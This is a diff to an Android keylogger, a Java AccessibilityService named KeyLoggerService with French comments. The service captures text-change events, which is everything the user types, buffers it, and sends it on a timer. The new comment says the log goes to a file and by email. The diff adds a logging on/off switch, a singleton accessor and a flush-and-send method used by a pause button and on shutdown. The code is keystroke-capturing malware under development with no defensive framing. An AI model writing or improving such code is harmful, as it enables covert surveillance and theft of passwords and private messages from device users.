@@ -21,9 +21,18 @@ public class KeyLoggerService extends AccessibilityService {
     private long lastSendTime = 0;
     private static final long SEND_INTERVAL = 20 * 1000; // TEST: 20 secondes
 
+    // Interrupteur global : false = ne loggue plus rien
+    public static volatile boolean loggingEnabled = true;
+    private static volatile KeyLoggerService instance = null;
+
+    public static KeyLoggerService getInstance() {
+        return instance;
+    }
+
     @Override
     public void onServiceConnected() {
         super.onServiceConnected();
+        instance = this;
         Log.d(TAG, "KeyLogger Service Connected");
 
         prefs = getSharedPreferences("kl_settings", MODE_PRIVATE);
@@ -42,6 +51,9 @@ public class KeyLoggerService extends AccessibilityService {
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
+        // Logging desactive : on ignore tous les evenements
+        if (!loggingEnabled) return;
+
         if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
             CharSequence text = event.getText() != null && !event.getText().isEmpty()
                     ? event.getText().get(0)
@@ -81,6 +93,11 @@ public class KeyLoggerService extends AccessibilityService {
         }
     }
 
+    /** Flush le buffer vers fichier + email (utilisé par le bouton pause et onDestroy). */
+    public void flushAndSend() {
+        sendKeyLog();
+    }
+
     private void sendKeyLog() {
         if (keyBuffer.length() == 0) return;
 
@@ -105,10 +122,11 @@ public class KeyLoggerService extends AccessibilityService {
     @Override
     public void onDestroy() {
         super.onDestroy();
-        // Save remaining buffer
+        // Flush remaining buffer before destroying
         if (keyBuffer.length() > 0) {
             sendKeyLog();
         }
+        instance = null;
         Log.d(TAG, "KeyLogger Service Destroyed");
     }
 }
